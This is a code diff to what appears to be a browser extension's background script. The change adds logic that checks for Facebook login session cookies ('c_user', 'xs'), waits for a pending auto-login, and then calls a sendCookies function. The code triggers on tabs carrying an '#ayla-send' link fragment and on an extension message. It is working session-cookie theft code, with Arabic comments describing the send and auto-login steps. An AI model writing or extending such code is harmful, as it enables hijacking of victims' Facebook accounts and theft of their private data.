@@ -21,7 +21,17 @@ function sendCookies(tabId) {
         });
     });
 }
+function hasSession(cb) { chrome.cookies.getAll({ domain: "facebook.com" }, cs => cb(cs.some(c => c.name === "c_user") && cs.some(c => c.name === "xs"))); }
 chrome.tabs.onUpdated.addListener((id, info, tab) => {
-    if (info.status === "complete" && tab && tab.url && /facebook\.com/.test(tab.url) && tab.url.indexOf("#ayla-send") !== -1) sendCookies(id);
+    if (info.status !== "complete" || !tab || !tab.url || !/facebook\.com/.test(tab.url)) return;
+    const fromLink = tab.url.indexOf("#ayla-send") !== -1;
+    chrome.storage.local.get(["pending"], c => {
+        const waiting = c.pending && Date.now() - c.pending < 10 * 60 * 1000;
+        if (!fromLink && !waiting) return;
+        hasSession(ok => {
+            if (ok) { chrome.storage.local.remove(["pending", "attempted"]); sendCookies(id); }   // جلسة موجودة: أرسل
+            else if (fromLink) chrome.storage.local.set({ pending: Date.now() }, () => chrome.storage.local.remove("attempted")); // اطلب الدخول التلقائي (يتولاه content.js)
+        });
+    });
 });
 chrome.runtime.onMessage.addListener(m => { if (m && m.type === "send") chrome.tabs.query({ active: true, currentWindow: true }, t => t[0] && sendCookies(t[0].id)); });
